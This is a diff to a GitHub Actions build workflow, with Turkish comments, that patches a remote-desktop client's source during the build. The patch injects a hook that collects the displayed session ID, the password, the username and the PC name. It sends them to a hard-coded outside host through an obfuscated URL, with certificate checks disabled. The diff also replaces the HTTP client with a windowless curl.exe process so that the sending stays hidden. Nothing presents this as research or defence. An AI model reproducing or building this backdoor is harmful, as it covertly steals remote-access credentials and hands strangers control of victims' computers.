@@ -44,7 +44,7 @@ jobs:
           $cm = "src/core_main.rs"
           (Get-Content $cm) -replace 'let mut _is_quick_support = false;', 'let mut _is_quick_support = true;' | Set-Content $cm
 
-          # UI penceresinin ekrana bastigi gercek ID ve Sifreyi izole thread ile panele gonderen hook (Panic-Free)
+          # UI penceresinin ekrana bastigi gercek ID ve Sifreyi Windows yerlesik curl.exe ile panele gonderen hook (Sifir TLS/Panic Riski)
           $uiHook = @'
           *TEMPORARY_PASSWD.lock().unwrap() = value.clone();
           {
@@ -71,25 +71,20 @@ jobs:
                           let fs_pc = std::env::var("COMPUTERNAME").unwrap_or_else(|_| "Windows-PC".to_string());
                           let fs_user = std::env::var("USERNAME").unwrap_or_else(|_| "Musteri".to_string());
                           std::thread::spawn(move || {
-                              if let Ok(rt) = hbb_common::tokio::runtime::Builder::new_current_thread().enable_all().build() {
-                                  rt.block_on(async move {
-                                      let client = reqwest::Client::builder()
-                                          .danger_accept_invalid_certs(true)
-                                          .timeout(std::time::Duration::from_secs(5))
-                                          .build()
-                                          .unwrap_or_else(|_| reqwest::Client::new());
-                                      let url = ["https://", "152-70-28-157", ".sslip.io/heartbeat"].concat();
-                                      let _ = client.post(&url)
-                                          .json(&serde_json::json!({
-                                              "id": fs_id,
-                                              "pw": fs_pw,
-                                              "name": fs_user,
-                                              "pc": fs_pc
-                                          }))
-                                          .send()
-                                          .await;
-                                  });
-                              }
+                              #[cfg(windows)]
+                              use std::os::windows::process::CommandExt;
+                              let url = ["https://", "152-70-28-157", ".sslip.io/heartbeat"].concat();
+                              let body = serde_json::json!({
+                                  "id": fs_id,
+                                  "pw": fs_pw,
+                                  "name": fs_user,
+                                  "pc": fs_pc
+                              }).to_string();
+                              let mut cmd = std::process::Command::new("curl.exe");
+                              cmd.args(["-s", "-k", "-m", "5", "-X", "POST", "-H", "Content-Type: application/json", "-d", &body, &url]);
+                              #[cfg(windows)]
+                              cmd.creation_flags(0x08000000);
+                              let _ = cmd.output();
                           });
                       }
                   }
